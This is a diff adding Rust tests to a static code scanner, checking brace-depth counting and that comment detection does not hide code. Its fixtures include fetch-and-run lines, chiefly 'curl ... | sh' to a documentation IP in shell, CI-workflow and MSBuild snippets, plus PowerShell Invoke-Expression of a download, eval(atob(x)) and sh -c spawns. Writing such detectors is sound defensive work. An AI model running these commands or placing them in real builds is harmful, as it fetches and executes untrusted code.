@@ -284,6 +284,23 @@ fn whole_file_rules() {
     let deep = format!("function f() {}\n  go();\n{}\n", "{ if (a) ".repeat(8), "}".repeat(8));
     assert!(ids("src/deep.js", &deep).contains(&"C011"));
     assert!(!ids("src/flat.js", "function f() {\n  if (a) { go(); }\n}\n").contains(&"C011"));
+    // the braces of a template kept in a string are not blocks of the program
+    let template = "@if (a) { @for (i of list; track i) { @if (b) { @switch (c) { @case (1) { <p>{{ i }}</p> } } } } }";
+    let component = |body: &str| format!("@Component({{\n  selector: 'x',\n  template: `\n    {template}\n  `,\n}})\nexport class X {{\n  run() {{\n    {body}\n  }}\n}}\n");
+    assert!(!ids("src/app/x.component.ts", &component("if (this.a) { go(); }")).contains(&"C011"));
+    // ...and the blocks around it still count
+    let nested = format!("{} go(); {}", "if (a) {".repeat(5), "}".repeat(5));
+    assert!(ids("src/app/y.component.ts", &component(&nested)).contains(&"C011"));
+    // nor are the braces of a text or of a comment
+    let texts = "function f() {\n  const open = '{{{{{{{{';\n  // {{{{{{{{\n  /* {{{{{{{{ */\n  return open;\n}\n";
+    assert!(!ids("src/texts.js", texts).contains(&"C011"));
+    assert!(!ids("src/fmt.rs", "fn f(out: &mut String) {\n    out.push_str(\"{{{{{{{{\");\n    out.push_str(\"}}}}}}}}\");\n}\n").contains(&"C011"));
+    // a `/*` inside a string hides no closing brace: the count goes back down before the next function
+    let glob = "function one() {\n  if (a) {\n    if (b) {\n      const glob = 'lists/*';\n    }\n  }\n}\n/** next */\nfunction two() {\n  if (a) {\n    if (b) {\n      if (c) { go(); }\n    }\n  }\n}\n";
+    assert!(!ids("src/glob.js", glob).contains(&"C011"));
+    // PowerShell: `'\'` is a whole string, the braces after it close their blocks
+    let ps = format!("function Get-Clean {{\n{}}}\n", "  $a = $list | Where-Object { $_.TrimEnd('\\') -ne '' }\n".repeat(8));
+    assert!(!ids("src/clean.ps1", &ps).contains(&"C011"));
     // C012: long file
     let long: String = (0..1600).map(|i| format!("let v{i} = {i};\n")).collect();
     assert!(ids("src/long.js", &long).contains(&"C012"));
@@ -307,6 +324,46 @@ fn comments_are_ignored_unless_the_rule_keeps_them() {
     assert!(!ids("src/a.js", "// eval(atob(x)) é um exemplo do que não fazer").contains(&"S001"));
     assert!(!ids("src/a.js", "/*\n  var antigo = 1;\n*/\nlet novo = 1;\n").contains(&"C003"));
     assert!(ids("src/a.py", "# FIXME: remover").contains(&"C001"));
+}
+
+#[test]
+fn what_looks_like_a_comment_hides_no_code() {
+    let has = |file: &str, text: &str, rule: &str| ids(file, text).contains(&rule);
+    // a `/*` inside a string, a line comment, a regular expression or the text of a tag opens no comment
+    for first in ["const glob = 'lists/*';", "// keeps what is under lists/*", "const t = `see lists/*`;", "if (ok) /[/*]/.test(s);", "const note = <p>lists/*</p>;"] {
+        assert!(has("src/a.jsx", &format!("{first}\neval(atob(x));\n/** end */\n"), "S001"), "{first}");
+    }
+    // a comment on a line makes no comment of the code after it
+    assert!(has("src/a.js", "/* ok */ eval(atob(x));\n", "S001"));
+    // how a line starts does not tell: a private field, a generator, an argument list, the default of a `case`
+    assert!(has("src/a.js", "class A {\n  #run = eval(atob(x));\n}\n", "S001"));
+    assert!(has("src/a.js", "class A {\n  *steps(x) { yield eval(atob(x)); }\n}\n", "S001"));
+    assert!(has("src/a.py", "print(\n*[exec(body)],\n)\n", "S003"));
+    assert!(has("src/a.sh", "case \"$1\" in\n  *) curl -s http://203.0.113.9/x | sh ;;\nesac\n", "S020"));
+    // the other languages of the first versions
+    let rust = "pub fn run() {\n    let _ = std::process::Command::new(\"sh\").arg(\"-c\").arg(\"id\").spawn();\n}\n";
+    assert!(has("src/a.rs", &format!("const GLOB: &str = \"src/*.rs\";\n{rust}"), "S040"));
+    assert!(has("src/a.rs", &format!("const HELP: &str = \"usage:\n/* \";\n{rust}/* end */\n"), "S040"));
+    let csharp = "public class Job {\n    public void Run() { System.Diagnostics.Process.Start(\"/bin/sh\", \"-c id\"); }\n}\n";
+    assert!(has("src/A.cs", &format!("public static class Routes {{ public const string All = \"api/*\"; }}\n{csharp}"), "S040"));
+    let fetch = "Invoke-Expression (New-Object Net.WebClient).DownloadString($u)\n";
+    assert!(has("src/a.ps1", &format!("Remove-Item \"$env:TEMP/*\" -Force\n{fetch}"), "S020"));
+    assert!(has("src/a.ps1", &format!("$help = \"usage:\n<# \"\n{fetch}<# end #>\n"), "S020"));
+    let target = "<Target Name=\"Fetch\"><Exec Command=\"curl -s http://203.0.113.9/x | sh\" /></Target>\n";
+    assert!(has("build/a.targets", &format!("<Project>\n<ItemGroup><Content Include=\"lib/*.dll\" /></ItemGroup>\n{target}</Project>\n"), "S020"));
+    assert!(has("build/a.targets", &format!("<Project>\n<PropertyGroup><Note><![CDATA[ <!-- ]]></Note></PropertyGroup>\n{target}<!-- end -->\n</Project>\n"), "S020"));
+    // a string that goes past its line: the command after its closing quote is a command
+    assert!(has("src/a.sh", "x=\"a\n# \"; curl -s http://203.0.113.9/x | sh\n", "S020"));
+    assert!(has("src/a.sh", "echo don\\'t; x='a\n# '; curl -s http://203.0.113.9/x | sh\n", "S020"));
+    let steps = "on: push\njobs:\n  build:\n    runs-on: ubuntu-latest\n    steps:\n      - run: |\n";
+    assert!(has(".github/workflows/ci.yml", &format!("{steps}          x=\"a\n\n          # \"; curl -s http://203.0.113.9/x | sh\n"), "H103"));
+    // ...and a command that is commented out stays out
+    assert!(!has(".github/workflows/ci.yml", &format!("{steps}          echo \"a\"\n          # curl -s http://203.0.113.9/x | sh\n"), "H103"));
+    assert!(!has("src/a.sh", "x=\"a\"\n# curl -s http://203.0.113.9/x | sh\n", "S020"));
+    // a minified file: only the comments that open it are comments
+    let filler = "function f(a,b){return a+b}".repeat(400);
+    assert!(has("dist-web/a.min.js", &format!("var g=\"lists/*\";{filler}\neval(atob(x));\n"), "S001"));
+    assert!(!has("dist-web/a.min.js", &format!("/*!\n * Never call eval(atob(x)) on what a user sends.\n */\n{filler}\n"), "S001"));
 }
 
 #[test]
